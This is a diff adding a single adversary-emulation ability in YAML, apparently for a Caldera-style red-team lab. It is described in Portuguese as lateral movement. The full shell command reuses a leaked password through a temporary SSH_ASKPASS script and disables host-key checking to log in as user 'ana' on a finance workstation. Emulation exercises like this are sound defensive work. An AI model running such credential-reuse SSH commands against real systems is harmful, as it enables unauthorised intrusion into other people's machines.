@@ -1,0 +1,14 @@
+- id: 7c3e1a90-1b2c-4d3e-8f40-000000000003
+  name: BSDCorp - Lateral SSH financeiro (ana)
+  description: >
+    Reuso da senha vazada da VAmPI (pass1) para autenticar como ana no workstation-financeiro
+    via SSH (askpass, sem sshpass). Prova de acesso. Validado ao vivo.
+  tactic: lateral-movement
+  technique:
+    attack_id: T1021.004
+    name: "Remote Services: SSH"
+  platforms:
+    linux:
+      sh:
+        command: |
+          AP=$(mktemp); printf '#!/bin/sh\necho %s\n' '#{bsdcorp.cred.password}' > "$AP"; chmod +x "$AP"; SSH_ASKPASS="$AP" SSH_ASKPASS_REQUIRE=force ssh -o PreferredAuthentications=password -o PubkeyAuthentication=no -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=8 -o LogLevel=ERROR ana@172.19.0.2 'echo ACESSO_FINANCEIRO; id; hostname'; RC=$?; rm -f "$AP"; exit $RC
